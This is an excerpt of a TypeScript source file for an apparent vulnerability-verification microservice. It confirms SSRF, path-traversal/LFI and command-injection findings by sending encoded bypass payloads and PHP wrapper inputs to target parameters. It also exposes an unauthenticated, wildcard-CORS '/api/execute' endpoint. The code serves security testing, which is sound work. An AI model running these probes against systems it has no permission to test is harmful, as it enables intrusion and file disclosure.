+   768→   768→              proofOfConcept: `Successfully reached internal endpoint: ${test.payload}\nIndicator matched: ${indicator}`,
+   769→   769→              timestamp: new Date(),
+   770→   770→              durationMs: 0,
+   771→   771→            };
+   772→   772→          }
+   773→   773→        }
+   774→   774→
+   775→   775→        // Fast response from internal service might indicate SSRF
+   776→   776→        if (elapsed < 3000 && (response.status === 200 || response.status === 403 || response.status === 404)) {
+   777→   777→          // Additional check: compare with external URL timing
+   778→   778→          url.searchParams.set(param, 'https://example.com');
+   779→   779→          const extStart = Date.now();
+   780→   780→          const extResp = await this.httpClient.get(url.toString());
+   781→   781→          const extElapsed = Date.now() - extStart;
+   782→   782→
+   783→   783→          // If internal was significantly faster, likely SSRF
+   784→   784→          if (elapsed < extElapsed * 0.5 && elapsed < 2000) {
+   785→   785→            return {
+   786→   786→              vulnerabilityId: vulnId,
+   787→   787→              isVerified: true,
+   788→   788→              confidence: 0.7,
+   789→   789→              method: 'response_diff',
+   790→   790→              evidence: `Internal (${elapsed}ms) vs External (${extElapsed}ms)\nPossible internal access detected`,
+   791→   791→              proofOfConcept: `Timing analysis suggests internal network access`,
+   792→   792→              timestamp: new Date(),
+   793→   793→              durationMs: 0,
+   794→   794→            };
+   795→   795→          }
+   796→   796→        }
+   797→   797→      } catch (error) {
+   798→   798→        // Connection errors to internal IPs might also indicate SSRF
+   799→   799→        if (String(error).includes('ECONNREFUSED') || String(error).includes('ENOTFOUND')) {
+   800→   800→          return {
+   801→   801→            vulnerabilityId: vulnId,
+   802→   802→            isVerified: true,
+   803→   803→            confidence: 0.8,
+   804→   804→            method: 'response_diff',
+   805→   805→            evidence: `Connection to internal address resulted in: ${error}\nThis behavior differs from normal requests.`,
+   806→   806→            proofOfConcept: `Application attempted connection to internal IP: ${test.payload}`,
+   807→   807→            timestamp: new Date(),
+   808→   808→            durationMs: 0,
+   809→   809→          };
+   810→   810→        }
+   811→   811→        continue;
+   812→   812→      }
+   813→   813→    }
+   814→   814→
+   815→   815→    return {
+   816→   816→      vulnerabilityId: vulnId,
+   817→   817→      isVerified: false,
+   818→   818→      confidence: 0.25,
+   819→   819→      method: 'content_analysis',
+   820→   820→      evidence: 'No evidence of successful internal service access',
+   821→   821→      timestamp: new Date(),
+   822→   822→      durationMs: 0,
+   823→   823→    };
+   824→   824→  }
+   825→   825→
+   826→   826→  // ==========================================================================
+   827→   827→  // PATH TRAVERAL / LFI VERIFICATION
+   828→   828→  // ==========================================================================
+   829→   829→
+   830→   830→  private async verifyPathTraversal(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   831→   831→    const url = new URL(vuln.url);
+   832→   832→    const param = vuln.parameter || '';
+   833→   833→    const vulnId = `lfi-${param}`;
+   834→   834→
+   835→   835→    for (const test of VERIFICATION_PAYLOADS.pathTraversal.filePatterns) {
+   836→   836→      try {
+   837→   837→        // Try various encoding bypasses
+   838→   838→        const encodings = [
+   839→   839→          test.payload,
+   840→   840→          test.payload.replace(/\//g, '%2f'),
+   841→   841→          test.payload.replace(/\//g, '%2F'),
+   842→   842→          '..%2f' + test.payload.replace(/^\//, ''),
+   843→   843→          '....//' + test.payload.replace(/^\//, ''),
+   844→   844→        ];
+   845→   845→
+   846→   846→        for (const encodedPayload of encodings) {
+   847→   847→          url.searchParams.set(param, encodedPayload);
+   848→   848→          const response = await this.httpClient.get(url.toString());
+   849→   849→
+   850→   850→          for (const indicator of test.indicators) {
+   851→   851→            if (indicator.test(response.body)) {
+   852→   852→              return {
+   853→   853→                vulnerabilityId: vulnId,
+   854→   854→                isVerified: true,
+   855→   855→                confidence: 0.97,
+   856→   856→                method: 'content_analysis',
+   857→   857→                evidence: `File content leaked!\nFile: ${test.payload}\nPreview: ${response.body.substring(0, 600)}`,
+   858→   858→                proofOfConcept: `Successfully read file using path traversal\nPayload: ${encodedPayload}`,
+   859→   859→                timestamp: new Date(),
+   860→   860→                durationMs: 0,
+   861→   861→              };
+   862→   862→            }
+   863→   863→          }
+   864→   864→        }
+   865→   865→      } catch {
+   866→   866→        continue;
+   867→   867→      }
+   868→   868→    }
+   869→   869→
+   870→   870→    // Try PHP wrappers if not already verified
+   871→   871→    for (const test of VERIFICATION_PAYLOADS.pathTraversal.phpWrappers) {
+   872→   872→      try {
+   873→   873→        url.searchParams.set(param, test.payload);
+   874→   874→        const response = await this.httpClient.get(url.toString());
+   875→   875→
+   876→   876→        if (test.indicator.test(response.body.trim())) {
+   877→   877→          return {
+   878→   878→            vulnerabilityId: vulnId,
+   879→   879→            isVerified: true,
+   880→   880→            confidence: 0.94,
+   881→   881→            method: 'content_analysis',
+   882→   882→            evidence: `PHP wrapper exploitation successful!\nPreview: ${response.body.substring(0, 400)}`,
+   883→   883→            proofOfConcept: `PHP filter wrapper allowed file reading\nPayload: ${test.payload}`,
+   884→   884→            timestamp: new Date(),
+   885→   885→            durationMs: 0,
+   886→   886→          };
+   887→   887→        }
+   888→   888→      } catch {
+   889→   889→        continue;
+   890→   890→      }
+   891→   891→    }
+   892→   892→
+   893→   893→    return {
+   894→   894→      vulnerabilityId: vulnId,
+   895→   895→      isVerified: false,
+   896→   896→      confidence: 0.3,
+   897→   897→      method: 'content_analysis',
+   898→   898→      evidence: 'Could not confirm file content disclosure',
+   899→   899→      timestamp: new Date(),
+   900→   900→      durationMs: 0,
+   901→   901→    };
+   902→   902→  }
+   903→   903→
+   904→   904→  // ==========================================================================
+   905→   905→  // COMMAND INJECTION VERIFICATION
+   906→   906→  // ==========================================================================
+   907→   907→
+   908→   908→  private async verifyCommandInjection(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   909→   909→    const url = new URL(vuln.url);
+   910→   910→    const param = vuln.parameter || '';
+   911→   911→    const vulnId = `cmdi-${param}`;
+   912→   912→
+   913→   913→    for (const test of VERIFICATION_PAYLOADS.commandInjection.safeCommands) {
+   914→   914→      try {
+   915→   915→        url.searchParams.set(param, test.payload);
+   916→   916→        const response = await this.httpClient.get(url.toString());
+   917→   917→
+   918→   918→        for (const indicator of test.indicators) {
+   919→   919→          if (indicator.test(response.body.trim())) {
+   920→   920→            return {
+   921→   921→              vulnerabilityId: vulnId,
+   922→   922→              isVerified: true,
+   923→   923→              confidence: 0.96,
+   924→   924→              method: 'content_analysis',
+   925→   925→              evidence: `Command output captured!\nCommand: ${test.payload}\nOutput: ${response.body.trim().substring(0, 400)}`,
+   926→   926→              proofOfConcept: `Arbitrary command execution verified\nExecuted: ${test.payload}\nOutput matches known pattern.`,
+   927→   927→              timestamp: new Date(),
+   928→   928→              durationMs: 0,
+   929→   929→            };
+   930→   930→          }
+   931→   931→        }
+   932→   932→      } catch {
+   933→   933→        continue;
+   934→   934→      }
+   935→   935→    }
+   936→   936→
+   937→   937→    return {
+   938→   938→      vulnerabilityId: vulnId,
+   939→   939→      isVerified: false,
+   940→   940→      confidence: 0.2,
+   941→   941→      method: 'content_analysis',
+   942→   942→      evidence: 'No command output detected in response',
+   943→   943→      timestamp: new Date(),
+   944→   944→      durationMs: 0,
+   945→   945→    };
+   946→   946→  }
+   947→   947→
+   948→   948→  // ==========================================================================
+   949→   949→  // GENERIC VERIFICATION (fallback)
+   950→   950→  // ==========================================================================
+   951→   951→
+   952→   952→  private async verifyGeneric(vuln: VulnerabilityToVerify): Promise<VerificationResult> {
+   953→   953→    // For unknown types, re-test with original payload and check consistency
+   954→   954→    try {
+   955→   955→      const response = await this.httpClient.get(vuln.url);
+   956→   956→      
+   957→   957→      // Check if original evidence still exists
+   958→   958→      const evidenceStillPresent = response.body.includes(
+   959→   959→        vuln.evidence.substring(0, 100)
+   960→   960→      );
+   961→   961→
+   962→   962→      return {
+   963→   963→        vulnerabilityId: vuln.id,
+   964→   964→        isVerified: evidenceStillPresent,
+   965→   965→        confidence: evidenceStillPresent ? 0.7 : 0.4,
+   966→   966→        method: 'content_analysis',
+   967→   967→        evidence: evidenceStillPresent 
+   968→   968→          ? 'Original evidence consistently reproduced' 
+   969→   969→          : 'Evidence could not be reproduced',
+   970→   970→        timestamp: new Date(),
+   971→   971→        durationMs: 0,
+   972→   972→      };
+   973→   973→    } catch {
+   974→   974→      return {
+   975→   975→        vulnerabilityId: vuln.id,
+   976→   976→        isVerified: false,
+   977→   977→        confidence: 0.3,
+   978→   978→        method: 'content_analysis',
+   979→   979→        evidence: 'Unable to re-test vulnerability',
+   980→   980→        timestamp: new Date(),
+   981→   981→        durationMs: 0,
+   982→   982→      };
+   983→   983→    }
+   984→   984→  }
+   985→   985→
+   986→   986→  /**
+   987→   987→   * Get all verification results
+   988→   988→   */
+   989→   989→  public getResults(): Map<string, VerificationResult> {
+   990→   990→    return this.results;
+   991→   991→  }
+   992→   992→
+   993→   993→  /**
+   994→   994→   * Clear cached results
+   995→   995→   */
+   996→   996→  public clearResults(): void {
+   997→   997→    this.results.clear();
+   998→   998→  }
+   999→   999→}
+  1000→  1000→
+  1001→  1001→// ============================================================================
+  1002→  1002→// EXPORTS
+  1003→  1003→// ============================================================================
+  1004→  1004→
+  1005→  1005→export default NativeExploitVerifier;
+  1006→  1006→
+  1007→  1007→// ============================================================================
+  1008→  1008→// HTTP SERVER - Microservice Endpoint
+  1009→  1009→// ============================================================================
+  1010→  1010→
+  1011→  1011→const SERVER_PORT = parseInt(process.env.PORT || '3011', 10);
+  1012→  1012→
+  1013→  1013→const server = Bun.serve({
+  1014→  1014→  port: SERVER_PORT,
+  1015→  1015→  async fetch(req: Request): Promise<Response> {
+  1016→  1016→    const url = new URL(req.url);
+  1017→  1017→    
+  1018→  1018→    // CORS headers
+  1019→  1019→    const corsHeaders = {
+  1020→  1020→      'Access-Control-Allow-Origin': '*',
+  1021→  1021→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1022→  1022→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1023→  1023→    };
+  1024→  1024→    
+  1025→  1025→    if (req.method === 'OPTIONS') {
+  1026→  1026→      return new Response(null, { status: 204, headers: corsHeaders });
+  1027→  1027→    }
+  1028→  1028→    
+  1029→  1029→    // Health check
+  1030→  1030→    if (url.pathname === '/health' && req.method === 'GET') {
+  1031→  1031→      return Response.json({
+  1032→  1032→        status: 'ok',
+  1033→  1033→        service: 'exploit-verifier',
+  1034→  1034→        version: '1.0.0',
+  1035→  1035→        timestamp: new Date().toISOString(),
+  1036→  1036→        endpoints: ['/health', '/api/execute'],
+  1037→  1037→      }, { headers: corsHeaders });
+  1038→  1038→    }
+  1039→  1039→    
+  1040→  1040→    // Execute endpoint
+  1041→  1041→    if (url.pathname === '/api/execute' && req.method === 'POST') {
+  1042→  1042→      try {
+  1043→  1043→        const body = await req.json();
+  1044→  1044→        const { vulnerability, timeout, oobCallbackUrl } = body;
+  1045→  1045→        
+  1046→  1046→        if (!vulnerability) {
+  1047→  1047→          return Response.json({ 
+  1048→  1048→            success: false, 
+  1049→  1049→            error: 'Missing required parameter: vulnerability' 
+  1050→  1050→          }, { status: 400, headers: corsHeaders });
+  1051→  1051→        }
+  1052→  1052→        
+  1053→  1053→        // Validate required vulnerability fields
+  1054→  1054→        if (!vulnerability.id || !vulnerability.type || !vulnerability.url) {
+  1055→  1055→          return Response.json({ 
+  1056→  1056→            success: false, 
+  1057→  1057→            error: 'Vulnerability must have id, type, and url fields' 
+  1058→  1058→          }, { status: 400, headers: corsHeaders });
+  1059→  1059→        }
+  1060→  1060→        
+  1061→  1061→        const verifier = new NativeExploitVerifier({
+  1062→  1062→          timeout,
+  1063→  1063→          oobCallbackUrl,
+  1064→  1064→        });
+  1065→  1065→        
+  1066→  1066→        // Set a timeout for verification (5 minutes max)
+  1067→  1067→        const verifyPromise = verifier.verify(vulnerability);
+  1068→  1068→        const timeoutPromise = new Promise((_, reject) => 
+  1069→  1069→          setTimeout(() => reject(new Error('Verification timeout exceeded (5 minutes)')), 300000)
+  1070→  1070→        );
+  1071→  1071→        
+  1072→  1072→        const result = await Promise.race([verifyPromise, timeoutPromise]);
+  1073→  1073→        
+  1074→  1074→        return Response.json({
+  1075→  1075→          success: true,
+  1076→  1076→          data: result,
+  1077→  1077→        }, { headers: corsHeaders });
+  1078→  1078→      } catch (error) {
+  1079→  1079→        return Response.json({ 
+  1080→  1080→          success: false, 
+  1081→  1081→          error: error instanceof Error ? error.message : String(error) 
+  1082→  1082→        }, { status: 500, headers: corsHeaders });
+  1083→  1083→      }
+  1084→  1084→    }
+  1085→  1085→    
+  1086→  1086→    return Response.json({ error: 'Not Found' }, { status: 404, headers: corsHeaders });
+  1087→  1087→  },
+  1088→  1088→});
+  1089→  1089→
+  1090→  1090→console.log(`[exploit-verifier] Service running on port ${SERVER_PORT}`);
+  1091→  1091→export { server };
+  1092→  1092→
